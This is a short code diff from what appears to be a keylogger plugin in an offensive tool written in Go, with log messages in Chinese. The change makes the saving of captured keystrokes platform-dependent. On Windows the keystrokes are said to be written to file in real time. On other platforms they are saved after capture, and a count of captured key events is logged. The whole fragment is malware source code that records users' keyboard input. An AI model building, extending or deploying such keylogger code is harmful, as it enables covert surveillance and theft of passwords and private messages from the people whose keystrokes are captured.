@@ -144,9 +144,13 @@ func (p *KeyloggerPlugin) startKeylogging(ctx context.Context) error {
 		return fmt.Errorf("键盘记录失败: %v", err)
 	}
 	
-	// 保存记录的键盘输入到文件
-	if err := p.saveKeysToFile(); err != nil {
-		common.LogError(fmt.Sprintf("保存键盘记录失败: %v", err))
+	// Windows平台已经实时写入文件，其他平台保存到文件
+	if runtime.GOOS != "windows" {
+		if err := p.saveKeysToFile(); err != nil {
+			common.LogError(fmt.Sprintf("保存键盘记录失败: %v", err))
+		}
+	} else {
+		common.LogInfo("Windows平台已实时写入文件，无需再次保存")
 	}
 	
 	common.LogInfo(fmt.Sprintf("键盘记录完成，捕获了 %d 个键盘事件", len(p.keyBuffer)))
